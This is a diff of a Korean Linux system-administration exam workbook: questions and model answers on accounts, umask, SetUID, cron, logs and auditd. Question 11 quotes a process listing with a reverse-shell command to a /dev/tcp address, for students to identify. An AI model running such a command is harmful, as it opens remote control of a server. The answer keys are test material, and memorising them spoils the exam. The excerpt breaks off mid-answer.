@@ -12,6 +12,16 @@
 <h1>유닉스·리눅스 시스템 관리 실무 — 문제편</h1>
 <p class="lead">실기 시스템 영역에서 되풀이되는 유형을 32문제로 묶었다. 01~20번은 단답형, 21~27번은 서술형, 28~32번은 실무형이다. 배점은 실제 시험과 같게 단답형 3점, 서술형 12점, 실무형 16점이다. 단답형은 명령 한 줄·숫자·용어로 답하고, 서술형은 "판단 + 근거 + 조치"의 골격으로, 실무형은 주어진 출력에서 값을 인용해 답한다. 개념은 <a href="../concepts/k02-unix-ops.html">실기 02장 개념(실습)편</a>을 본다. 해설마다 모범답안, 인정 답안, 채점 기준(부분 점수), 해설을 붙였다. 출력 예시는 RHEL 계열 형식을 기본으로 한다.</p>
 
+<nav class="toc">
+<strong>순서</strong>
+<ol>
+<li><a href="#p1">단답형 (01~20)</a></li>
+<li><a href="#p2">서술형 (21~27)</a></li>
+<li><a href="#p3">실무형 (28~32)</a></li>
+<li><a href="#p4">빠른 정답표</a></li>
+</ol>
+</nav>
+
 <div class="tip"><strong>푸는 요령</strong>
 <ul>
 <li>명령을 쓰는 문제는 옵션 하나가 틀려도 오답 처리되는 경우가 많다. 특히 <code>find -perm</code>의 앞 기호(<code>-</code>, <code>/</code>), <code>awk</code>의 필드 번호, <code>chage</code>의 대소문자 옵션을 확인한다.</li>
@@ -19,13 +29,13 @@
 </ul>
 </div>
 
-<h2>단답형 (01~20)</h2>
+<h2 id="p1">단답형 (01~20)</h2>
 
 <section class="q" id="q01">
   <div class="q-head"><span class="q-no">01</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">계정</span><span class="tag">난이도 하</span><span class="tag hot">빈출</span></div>
   <p class="q-body">/etc/passwd에서 UID가 0인 계정의 이름만 출력하는 awk 명령을 한 줄로 쓰시오.</p>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> <code>awk -F: '$3==0 {print $1}' /etc/passwd</code></p>
     <p><strong>인정 답안</strong>: <code>awk -F: '$3==0{print $1}' /etc/passwd</code>, <code>awk -F':' '$3 == "0" {print $1}' /etc/passwd</code>. 이름까지 출력되면 <code>awk -F: '$3==0' /etc/passwd</code>(줄 전체 출력)도 부분 인정.</p>
     <ul><li>채점 기준: 구분자 지정(<code>-F:</code>) 1점, 셋째 필드 조건 1점, 첫째 필드 출력 1점.</li></ul>
@@ -39,7 +49,7 @@
   <pre><code>lee:!$6$Hn2v...생략...:20758:0:99999:7:::</code></pre>
   <div class="write-lines"></div>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> 패스워드 잠금(패스워드 인증 불가) 상태. <code>passwd -l lee</code>, <code>usermod -L lee</code></p>
     <ul><li>채점 기준: 상태 1점, 명령 각 1점. "계정 삭제", "계정 만료"는 상태 0점.</li></ul>
     <p>해설: 잠금 명령은 해시 앞에 <code>!</code>를 붙여 어떤 패스워드로도 일치할 수 없게 만든다. 원래 해시는 남아 있어 <code>passwd -u</code>·<code>usermod -U</code>로 되돌린다. RHEL 계열의 <code>passwd -l</code>은 <code>!!</code> 두 개를 붙이고(<code>passwd -S</code>에서 LK), <code>usermod -L</code>과 Debian·Ubuntu의 <code>passwd -l</code>은 <code>!</code> 하나를 붙인다. 둘 다 "<code>!</code>로 시작"이므로 판정은 같다. 관련 개념: 해시 비교 방식의 인증은 입력 패스워드로 계산한 crypt(3) 결과가 저장값과 같아야 통과하는데, crypt 결과는 <code>!</code>로 시작할 수 없으므로 잠긴 해시와는 결코 일치하지 않는다. 패스워드 잠금은 SSH(Secure Shell) 공개키(Public Key) 인증을 막지 못하므로 계정을 완전히 막으려면 <code>usermod -e 1</code>로 계정 만료일을 함께 설정한다.</p>
@@ -52,7 +62,7 @@
   <pre><code>park:$6$Tq...생략...:20758:1:60:7:14::</code></pre>
   <div class="write-lines"></div>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> (1) 2026-12-31 (2) 2027-01-14</p>
     <ul><li>채점 기준: 각 1.5점. 계산식(③ + ⑤, 만료일 + ⑦)이 맞고 날짜가 하루 차이 나는 답(경계일 포함 여부의 해석 차이)은 정답으로 인정한다. 계산식 없이 날짜만 틀리면 0점.</li></ul>
     <p>해설: ④ 최소 1일, ⑤ 최대 60일, ⑥ 경고 7일, ⑦ 비활성 14일이다. 만료일 = 2026-11-01 + 60일 = 2026-12-31(11월 30일까지 29일, 12월 31일까지 31일). 만료 후 14일 동안은 로그인할 때 새 패스워드를 강제하고, 그 뒤인 2027-01-14부터는 패스워드로 로그인할 수 없다. ⑧ 계정 만료일은 비어 있으므로 계정 자체의 만료는 없다. 경계일(만료일 당일, +14일 당일)을 포함하는지는 구현의 비교식(오늘 &gt; 변경일 + 최대 일수 등)에 따라 하루 차이가 날 수 있어, 시험 답안은 개념편 3절의 계산 규칙(변경일 + 최대 일수, 만료일 + 비활성 일수)대로 쓰면 된다.</p>
@@ -63,7 +73,7 @@
   <div class="q-head"><span class="q-no">04</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">패스워드 수명</span><span class="tag">난이도 하</span></div>
   <p class="q-body">계정 kim이 다음 로그인 때 반드시 패스워드를 바꾸도록 하는 chage 명령을 쓰시오.</p>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> <code>chage -d 0 kim</code></p>
     <p><strong>인정 답안</strong>: <code>chage --lastday 0 kim</code>. (chage가 아닌 <code>passwd -e kim</code>은 같은 효과지만 문제가 chage를 지정했으므로 부분 점수)</p>
     <ul><li>채점 기준: 옵션 <code>-d 0</code> 2점, 계정명 1점.</li></ul>
@@ -75,7 +85,7 @@
   <div class="q-head"><span class="q-no">05</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">umask</span><span class="tag">난이도 하</span><span class="tag hot">빈출</span></div>
   <p class="q-body">umask가 027일 때 새로 만든 일반 파일과 디렉터리의 권한을 각각 8진수와 기호로 쓰시오.</p>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> 파일 640 (rw-r-----), 디렉터리 750 (rwxr-x---)</p>
     <ul><li>채점 기준: 파일·디렉터리 각 1.5점(8진수와 기호 중 하나만 맞으면 0.75점).</li></ul>
     <p>해설: 최종 권한 = 요청 권한 AND (NOT umask). 파일 요청 666에서 그룹 자리의 w(2), 기타 자리의 rwx(7)를 끄면 640, 디렉터리 777에서 같은 비트를 끄면 750이다. 기타 사용자에게 아무 권한도 주지 않는 서버 권장값이다.</p>
@@ -86,7 +96,7 @@
   <div class="q-head"><span class="q-no">06</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">umask</span><span class="tag">난이도 상</span></div>
   <p class="q-body">umask가 0036일 때 새로 만든 일반 파일과 디렉터리의 권한을 8진수로 쓰시오.</p>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> 파일 640, 디렉터리 741</p>
     <ul><li>채점 기준: 각 1.5점. 뺄셈으로 구한 630(파일)은 0점.</li></ul>
     <p>해설: 맨 앞 0은 특수 권한 자리라 무시한다. 파일: 소유자 6 그대로, 그룹 6(rw-)에서 3(w+x)을 끄면 4(r--), 기타 6에서 6을 끄면 0 → 640. 디렉터리: 7, 7에서 3을 끄면 4, 7에서 6(r+w)을 끄면 1(x) → 741(rwxr----x). 뺄셈(666−036=630)은 그룹 자리에서 원래 없던 x를 빼는 셈이 되어 틀린다.</p>
@@ -97,7 +107,7 @@
   <div class="q-head"><span class="q-no">07</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">umask</span><span class="tag">난이도 중</span></div>
   <p class="q-body">새 파일은 600, 새 디렉터리는 700이 되도록 하는 umask 값을 쓰고, 그 값을 기호 형식(umask -S의 출력 형식)으로 나타내시오.</p>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> 077, <code>u=rwx,g=,o=</code></p>
     <p><strong>인정 답안</strong>: 0077.</p>
     <ul><li>채점 기준: umask 2점, 기호 형식 1점.</li></ul>
@@ -111,7 +121,7 @@
   <pre><code>-rwSr--r--. 1 root root 18432 Dec  1 09:10 /opt/app/runner</code></pre>
   <div class="write-lines"></div>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> SetUID 비트는 설정되어 있으나 소유자 실행 권한(x)이 없다. 실행할 수 없는 파일이므로 SetUID는 효과가 없다(설정 실수로 보고 확인한다).</p>
     <ul><li>채점 기준: "SetUID + 실행 권한 없음" 2점, 효과 없음(또는 설정 오류) 1점.</li></ul>
     <p>해설: SetUID는 실행 비트 자리에 겹쳐 표시한다. 소문자 s는 SetUID와 x가 모두 켜진 것, 대문자 S는 SetUID만 켜진 것이다. 8진수로는 4644다. 디렉터리의 대문자 T(스티키 비트[Sticky Bit]만 있고 기타 x 없음)도 같은 원리다.</p>
@@ -122,7 +132,7 @@
   <div class="q-head"><span class="q-no">09</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">특수 권한</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
   <p class="q-body">root 소유의 일반 파일 가운데 SetUID 또는 SetGID가 설정된 것을 모두 찾는 find 명령을 쓰시오(오류 메시지는 버린다).</p>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> <code>find / -user root -type f -perm /6000 2&gt;/dev/null</code></p>
     <p><strong>인정 답안</strong>: <code>find / -user root -type f \( -perm -4000 -o -perm -2000 \) 2&gt;/dev/null</code>, 뒤에 <code>-exec ls -l {} \;</code>나 <code>-ls</code>를 붙인 것.</p>
     <ul><li>채점 기준: 소유자 조건 0.75점, SetUID·SetGID 조건 1.5점(<code>-perm 6000</code>처럼 앞 기호 없이 쓰면 0점, <code>-perm -6000</code>은 "둘 다 설정"이므로 0.75점), 오류 버리기 0.75점.</li></ul>
@@ -135,7 +145,7 @@
   <p class="q-body">kim은 dev 그룹의 구성원이다. 다음 파일에 kim이 쓰기를 할 수 있는지 쓰고, 그 이유를 한 문장으로 쓰시오.</p>
   <pre><code>-r--rw-r--. 1 kim dev 512 Dec  7 10:00 memo.txt</code></pre>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> 쓸 수 없다. 접근하는 사용자가 파일 소유자와 같으면 소유자 권한(r--)만 적용되고 그룹 권한(rw-)은 검사하지 않기 때문이다.</p>
     <ul><li>채점 기준: 판정 1점, "소유자 칸에서 판정이 끝난다(세 칸을 합치지 않는다)" 2점.</li></ul>
     <p>해설: 커널은 소유자 → 그룹 → 기타 순으로 처음 맞는 부류 하나의 권한만 본다. 다만 kim은 소유자이므로 <code>chmod u+w memo.txt</code>로 스스로 권한을 바꾼 뒤 쓸 수는 있다. 같은 그룹의 다른 사용자(lee)는 그룹 칸 rw-가 적용되어 쓸 수 있다.</p>
@@ -148,7 +158,7 @@
   <pre><code>apache      1201    1180  0 Dec05 ?  00:00:00  \_ /usr/sbin/httpd -DFOREGROUND
 apache      4410    1201  0 14:31 ?  00:00:00  |   \_ sh -c bash -i &gt;&amp; /dev/tcp/203.0.113.45/4444 0&gt;&amp;1</code></pre>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> 리버스 셸</p>
     <p><strong>인정 답안</strong>: 리버스 셸(Reverse Shell), 리버스 커넥션. "웹셸"만 쓰면 부분 점수(셸을 띄운 수단일 수는 있으나 4410의 명령 자체는 리버스 셸이다).</p>
     <ul><li>채점 기준: 3점(웹셸만 쓰면 1점).</li></ul>
@@ -162,7 +172,7 @@ apache      4410    1201  0 14:31 ?  00:00:00  |   \_ sh -c bash -i &gt;&amp; /d
   <pre><code>lrwxrwxrwx. 1 root root 0 Dec  7 10:10 /proc/5120/exe -&gt; /dev/shm/.k (deleted)</code></pre>
   <div class="write-lines"></div>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> 실행 파일이 디스크에서 삭제되었지만 프로세스 5120이 그 파일을 여전히 실행 중(메모리에 적재·열림)이다. <code>lsof +L1</code></p>
     <ul><li>채점 기준: 의미 1.5점, 명령 1.5점.</li></ul>
     <p>해설: 파일 이름(디렉터리 항목)을 지워도 inode는 링크 수와 여는 프로세스 수가 모두 0이 될 때까지 남는다. <code>+L1</code>은 링크 수가 1 미만인 열린 파일을 고른다. 증거 확보를 위해 프로세스를 끝내기 전에 <code>cp /proc/5120/exe 보관경로</code>로 실행 파일을 복사한다.</p>
@@ -174,7 +184,7 @@ apache      4410    1201  0 14:31 ?  00:00:00  |   \_ sh -c bash -i &gt;&amp; /d
   <p class="q-body">(1) 옵션 없이 <code>kill PID</code>를 실행할 때 보내는 시그널의 이름과 번호, (2) 프로세스가 가로채거나 무시할 수 없는 시그널 두 가지의 이름을 쓰시오(리눅스 x86 기준).</p>
   <div class="write-lines"></div>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> (1) SIGTERM, 15 (2) SIGKILL(9), SIGSTOP(19)</p>
     <p><strong>인정 답안</strong>: TERM, KILL, STOP(SIG 접두어 생략).</p>
     <ul><li>채점 기준: (1) 이름·번호 각 0.75점, (2) 각 0.75점(네 항목 3점). SIGTSTP(20)은 가로챌 수 있으므로 그 항목 0점.</li></ul>
@@ -186,7 +196,7 @@ apache      4410    1201  0 14:31 ?  00:00:00  |   \_ sh -c bash -i &gt;&amp; /d
   <div class="q-head"><span class="q-no">14</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">서비스</span><span class="tag">난이도 하</span><span class="tag hot">빈출</span></div>
   <p class="q-body">systemd를 쓰는 서버에서 telnet.socket을 지금 중지하고 부팅 때도 자동으로 시작되지 않게 하는 명령을 한 줄로 쓰시오.</p>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> <code>systemctl disable --now telnet.socket</code></p>
     <p><strong>인정 답안</strong>: <code>systemctl stop telnet.socket; systemctl disable telnet.socket</code>(두 명령), <code>systemctl mask --now telnet.socket</code>.</p>
     <ul><li>채점 기준: 중지 1점, 자동 시작 해제 2점. stop만 쓰면 1점, disable만 쓰면 2점.</li></ul>
@@ -199,7 +209,7 @@ apache      4410    1201  0 14:31 ?  00:00:00  |   \_ sh -c bash -i &gt;&amp; /d
   <p class="q-body">사용자 crontab의 다음 항목이 언제 실행되는지 쓰시오.</p>
   <pre><code>0 */4 * * 1-5 /opt/chk.sh</code></pre>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> 월요일부터 금요일까지, 0·4·8·12·16·20시 정각(하루 6번)</p>
     <ul><li>채점 기준: 요일 1점, 시각 2점("4시간마다 정각"으로만 쓰면 1점).</li></ul>
     <p>해설: 필드 순서는 분, 시, 일, 월, 요일이다. <code>*/4</code>는 0부터 4 간격, <code>1-5</code>는 월~금(0·7=일요일)이다.</p>
@@ -210,7 +220,7 @@ apache      4410    1201  0 14:31 ?  00:00:00  |   \_ sh -c bash -i &gt;&amp; /d
   <div class="q-head"><span class="q-no">16</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">cron</span><span class="tag">난이도 하</span></div>
   <p class="q-body">매월 1일과 15일 03시 30분에 /root/backup.sh를 실행하는 root의 crontab 항목을 한 줄로 쓰시오.</p>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> <code>30 3 1,15 * * /root/backup.sh</code></p>
     <ul><li>채점 기준: 분·시 1점, 일 필드 <code>1,15</code> 1점, 월·요일 <code>* *</code>와 명령 1점. /etc/crontab 형식으로 계정 칸(<code>root</code>)을 넣어도 "root의 crontab"이 아닌 시스템 파일로 쓴 것이 분명하면 인정.</li></ul>
     <p>해설: 요일 칸까지 지정하면(예: <code>30 3 1,15 * 0</code>) 일과 요일이 OR로 결합되어 매주 일요일에도 실행된다. 요일 칸은 <code>*</code>로 둔다.</p>
@@ -221,7 +231,7 @@ apache      4410    1201  0 14:31 ?  00:00:00  |   \_ sh -c bash -i &gt;&amp; /d
   <div class="q-head"><span class="q-no">17</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">cron</span><span class="tag">난이도 중</span></div>
   <p class="q-body">/etc/cron.allow에는 kim만, /etc/cron.deny에는 kim과 lee가 적혀 있다. kim과 lee가 각각 crontab 명령을 쓸 수 있는지 쓰시오.</p>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> kim 사용 가능, lee 사용 불가</p>
     <ul><li>채점 기준: 각 1점, 근거("cron.allow가 있으면 cron.allow만 본다") 1점.</li></ul>
     <p>해설: cron.allow가 있으면 cron.deny는 보지 않고 allow 목록에 있는 사용자만 허용한다. kim은 deny에도 있지만 allow에 있으므로 허용된다. lee는 allow에 없으므로 거부된다. root는 두 파일과 상관없이 항상 쓸 수 있다.</p>
@@ -232,7 +242,7 @@ apache      4410    1201  0 14:31 ?  00:00:00  |   \_ sh -c bash -i &gt;&amp; /d
   <div class="q-head"><span class="q-no">18</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">로그</span><span class="tag">난이도 하</span><span class="tag hot">빈출</span></div>
   <p class="q-body">로그인 실패 이력이 기록되는 바이너리 로그 파일의 경로와, 그 파일을 읽는 명령을 쓰시오.</p>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> /var/log/btmp, <code>lastb</code></p>
     <p><strong>인정 답안</strong>: <code>last -f /var/log/btmp</code>.</p>
     <ul><li>채점 기준: 각 1.5점.</li></ul>
@@ -244,7 +254,7 @@ apache      4410    1201  0 14:31 ?  00:00:00  |   \_ sh -c bash -i &gt;&amp; /d
   <div class="q-head"><span class="q-no">19</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">journalctl</span><span class="tag">난이도 중</span></div>
   <p class="q-body">직전 부팅(현재 부팅의 바로 앞) 동안 sshd 서비스가 남긴 저널 로그만 보는 journalctl 명령을 쓰시오.</p>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> <code>journalctl -b -1 -u sshd</code></p>
     <p><strong>인정 답안</strong>: 옵션 순서가 바뀐 것, <code>-u sshd.service</code>, Debian 계열 유닛 이름 <code>ssh</code>.</p>
     <ul><li>채점 기준: <code>-b -1</code> 2점, <code>-u sshd</code> 1점.</li></ul>
@@ -256,14 +266,14 @@ apache      4410    1201  0 14:31 ?  00:00:00  |   \_ sh -c bash -i &gt;&amp; /d
   <div class="q-head"><span class="q-no">20</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">auditd</span><span class="tag">난이도 중</span></div>
   <p class="q-body">/etc/passwd 파일의 쓰기와 속성 변경을 감시하고 검색 키를 passwd_chg로 하는 auditctl 명령을 쓰시오.</p>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> <code>auditctl -w /etc/passwd -p wa -k passwd_chg</code></p>
     <ul><li>채점 기준: <code>-w 경로</code> 1점, <code>-p wa</code> 1점, <code>-k passwd_chg</code> 1점.</li></ul>
     <p>해설: <code>-p</code>의 r·w·x·a는 읽기, 쓰기, 실행, 속성(권한·소유자) 변경이다. a는 append가 아니다. 기록은 <code>ausearch -k passwd_chg -i</code>로 찾는다. auditctl로 넣은 규칙은 재부팅하면 사라지므로 /etc/audit/rules.d/*.rules에 쓰고 <code>augenrules --load</code>로 영구 적용한다. 리눅스 감사 시스템이 남기는 기록은 감사 로그(Audit Log)로 /var/log/audit/audit.log에 쌓인다.</p>
   </details>
 </section>
 
-<h2>서술형 (21~27)</h2>
+<h2 id="p2">서술형 (21~27)</h2>
 
 <section class="q" id="q21">
   <div class="q-head"><span class="q-no">21</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">su·sudo</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
@@ -271,7 +281,7 @@ apache      4410    1201  0 14:31 ?  00:00:00  |   \_ sh -c bash -i &gt;&amp; /d
   <div class="write-lines"></div>
   <div class="write-lines"></div>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span></p>
     <ol class="steps">
       <li>root 패스워드를 여러 사람이 공유하지 않아도 된다. sudo는 실행하는 사용자 자신의 패스워드로 인증한다.</li>
@@ -289,7 +299,7 @@ apache      4410    1201  0 14:31 ?  00:00:00  |   \_ sh -c bash -i &gt;&amp; /d
   <div class="write-lines"></div>
   <div class="write-lines"></div>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> <code>passwd -l</code>은 /etc/shadow의 패스워드 해시 앞에 <code>!</code>를 붙여 패스워드 인증만 실패하게 한다. park의 홈 디렉터리 <code>~/.ssh/authorized_keys</code>에 등록된 공개키로 인증하면 해시를 쓰지 않으므로 로그인이 된다. 조치: ① <code>usermod -e 1 park</code>(또는 <code>chage -E</code>로 지난 날짜)로 계정 자체를 만료시키고 ② authorized_keys를 삭제하며 ③ 로그인 셸을 <code>/sbin/nologin</code>으로 바꾼다. 필요 없으면 자료 보존 후 <code>userdel -r park</code>으로 삭제한다.</p>
     <ul><li>채점 기준: 원인(패스워드 잠금은 해시만 무효화, 공개키 인증은 별개) 6점, 조치 중 계정 만료 4점, 키 삭제 2점.</li></ul>
     <p>해설: 리눅스 로그인은 PAM의 auth(본인 확인)와 account(계정 상태 확인) 단계를 거친다. 패스워드 잠금은 auth 단계의 패스워드 비교에만 영향을 주고, 계정 만료일(shadow ⑧)은 account 단계에서 모든 인증 수단에 적용된다. 계정 만료일 값 0은 해석이 모호하므로 1을 쓴다. 계정 잠금(Account Lockout)이라는 말이 실무에서 여러 조작을 가리키므로 답안에는 무엇을 바꾸는지까지 쓴다.</p>
@@ -301,7 +311,7 @@ apache      4410    1201  0 14:31 ?  00:00:00  |   \_ sh -c bash -i &gt;&amp; /d
   <p class="q-body">umask 033에서 새 파일의 권한을 666에서 033을 빼 633으로 계산하면 틀리는 이유를 설명하고, 올바른 권한을 8진수와 기호로 쓰시오.</p>
   <div class="write-lines"></div>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> umask는 값을 빼는 것이 아니라 umask에서 1인 비트를 요청 권한에서 끄는 연산(요청 AND NOT umask)이다. 파일 요청값 666에는 x 비트가 없는데 umask의 3(w+x)을 빼면 6−3=3처럼 없던 x가 생기는 결과가 나온다. 올바른 결과는 그룹·기타 자리에서 w만 꺼진 644(rw-r--r--)다.</p>
     <ul><li>채점 기준: 비트 연산(끄기)이라는 설명 5점, 뺄셈의 오류 지적 2점, 644와 rw-r--r-- 5점.</li></ul>
     <p>해설: umask 자리에 홀수(1, 3, 5, 7)가 있을 때만 뺄셈과 결과가 달라진다. 디렉터리(777)는 모든 비트가 켜져 있어 뺄셈과 결과가 같다(744).</p>
@@ -314,7 +324,7 @@ apache      4410    1201  0 14:31 ?  00:00:00  |   \_ sh -c bash -i &gt;&amp; /d
   <div class="write-lines"></div>
   <div class="write-lines"></div>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> 위험: SetUID 파일은 누가 실행하든 실행하는 동안 소유자(root)의 유효 UID로 동작한다. 그 프로그램에 버퍼 오버플로(Buffer Overflow), 셸 탈출, 환경 변수 조작 같은 취약점이 있거나, 공격자가 셸 사본에 SetUID를 걸어 두면 일반 사용자가 root 권한을 얻는다. 점검: <code>find / -user root -type f -perm -4000 -exec ls -l {} \;</code>로 목록을 만들어 기준 목록과 비교하고, 숨김 디렉터리·/tmp·홈 디렉터리 아래의 SetUID 파일과 최근 생긴 파일을 확인한다. 조치: 불필요한 파일은 <code>chmod u-s</code>(또는 <code>chmod -s</code>)로 비트를 지우고, 필요한 파일은 목록을 문서화해 주기적으로 비교한다.</p>
     <ul><li>채점 기준: 유효 UID가 소유자로 바뀐다는 설명 4점, 취약점 결합 시 권한 상승(Privilege Escalation) 4점, 점검 명령 2점, 조치 명령 2점.</li></ul>
     <p>해설: SetUID 실행 시 RUID(Real UID, 실제 UID)는 실행한 사용자로 남고 EUID(Effective UID, 유효 UID)만 소유자로 바뀐다. 권한 검사는 EUID로 하므로 root 소유 SetUID 프로그램의 결함은 곧 권한 상승이다. 버퍼 오버플로는 실기 03장에서 다룬다.</p>
@@ -326,7 +336,7 @@ apache      4410    1201  0 14:31 ?  00:00:00  |   \_ sh -c bash -i &gt;&amp; /d
   <p class="q-body">/tmp의 권한이 <code>drwxrwxrwt</code>이다. 마지막 글자 t의 의미를 쓰고, 이것이 빠져 <code>drwxrwxrwx</code>가 되면 생기는 위험을 서술하시오.</p>
   <div class="write-lines"></div>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> t는 스티키 비트(와 기타 실행 권한)이다. 누구나 디렉터리에 파일을 만들 수 있지만, 파일을 지우거나 이름을 바꾸는 것은 그 파일의 소유자, 디렉터리 소유자, root만 할 수 있다. 빠지면 기타 사용자에게 쓰기 권한이 있으므로 다른 사용자의 임시 파일을 지우거나 같은 이름의 파일·심볼릭 링크(Symbolic Link)로 바꿔치기할 수 있어 서비스 방해나 임시 파일 공격으로 이어진다.</p>
     <ul><li>채점 기준: 의미(소유자만 삭제·이름 변경) 6점, 위험(타인 파일 삭제·바꿔치기) 6점. 조치 <code>chmod 1777 /tmp</code> 또는 <code>chmod +t /tmp</code>를 쓰면 가산 없이 인정.</li></ul>
     <p>해설: 디렉터리에서 파일을 지우는 것은 디렉터리 내용을 바꾸는 일이라 디렉터리의 w 권한으로 결정된다. 스티키 비트는 이 규칙에 "소유자만"이라는 제한을 더한다. 바꿔치기는 심볼릭 링크 공격(Symbolic Link Attack)의 전형적 무대다.</p>
@@ -339,7 +349,7 @@ apache      4410    1201  0 14:31 ?  00:00:00  |   \_ sh -c bash -i &gt;&amp; /d
   <div class="write-lines"></div>
   <div class="write-lines"></div>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span> uid(와 euid)는 그 시스템 호출(System Call)을 한 프로세스의 현재 사용자(유효 사용자)로, su나 sudo로 root가 되면 0으로 바뀐다. auid(감사 UID, 로그인 UID)는 사용자가 처음 로그인할 때 정해져 자식 프로세스에 상속되고 su·sudo로 바뀌지 않는다. 따라서 여러 사람이 root 권한을 쓰는 환경에서도 auid를 보면 "누가 로그인해서 root 권한으로 그 행위를 했는지"를 알 수 있다.</p>
     <ul><li>채점 기준: uid 설명 4점, auid가 로그인 시 정해지고 바뀌지 않는다 4점, 행위자 귀속(책임 추적) 4점.</li></ul>
     <p>해설: 로그인 경로의 pam_loginuid 모듈이 /proc/self/loginuid에 값을 쓴다. 로그인 없이 시작된 데몬의 auid는 설정되지 않은 값(4294967295, ausearch -i에서 unset)이다. 그래서 감사 규칙의 <code>-F auid&gt;=1000 -F auid!=4294967295</code>는 사람이 로그인해 한 일만 고르는 관용구다. 감사(Audit)의 목적인 책임 추적성(Accountability)을 커널 수준에서 보장하는 장치다.</p>
@@ -352,14 +362,14 @@ apache      4410    1201  0 14:31 ?  00:00:00  |   \_ sh -c bash -i &gt;&amp; /d
   <div class="write-lines"></div>
   <div class="write-lines"></div>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
